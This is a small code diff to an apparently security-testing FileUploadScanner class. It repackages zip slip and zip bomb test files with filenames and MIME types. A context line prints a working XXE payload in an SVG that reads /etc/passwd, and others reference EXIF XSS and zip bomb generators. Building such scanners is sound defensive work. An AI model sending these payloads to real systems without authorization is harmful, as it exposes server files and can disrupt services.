@@ -128,10 +128,10 @@ class FileUploadScanner:
         files["exif_xss"] = self._create_exif_xss()
 
         # Zip slip
-        files["zip_slip"] = self._create_zip_slip()
+        files["zip_slip"] = (self._create_zip_slip(), "exploit.zip", "application/zip")
 
         # Zip bomb
-        files["zip_bomb"] = self._create_zip_bomb()
+        files["zip_bomb"] = (self._create_zip_bomb(), "bomb.zip", "application/zip")
 
         # XXE via SVG
         files["svg_xxe"] = (b'<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>', "xxe.svg", "image/svg+xml")
